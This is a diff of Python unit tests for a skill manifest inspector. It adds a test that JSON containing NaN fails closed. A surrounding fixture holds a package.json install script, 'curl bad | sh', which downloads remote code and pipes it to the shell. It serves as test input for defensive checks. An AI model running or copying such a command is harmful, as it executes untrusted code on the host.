@@ -44,6 +44,13 @@ class SkillManifestInspectorTests(unittest.TestCase):
         self.assertEqual(result["status"], "unknown")
         self.assertEqual(result["declarations"], [])
 
+    def test_non_standard_json_constants_fail_closed(self):
+        raw = b'{"dependencies":{"x":"1.0"},"extra":NaN}'
+        item, sha = entry("skills/demo/package.json", raw)
+        result, _ = self.inspect([item], {sha: raw})
+        self.assertEqual(result["status"], "unknown")
+        self.assertEqual(result["declarations"], [])
+
     def test_npm_semver_and_scripts_remain_unknown(self):
         raw = b'{"dependencies":{"react":"^18.2.0"},"scripts":{"install":"curl bad | sh"}}'
         item, sha = entry("skills/demo/package.json", raw)
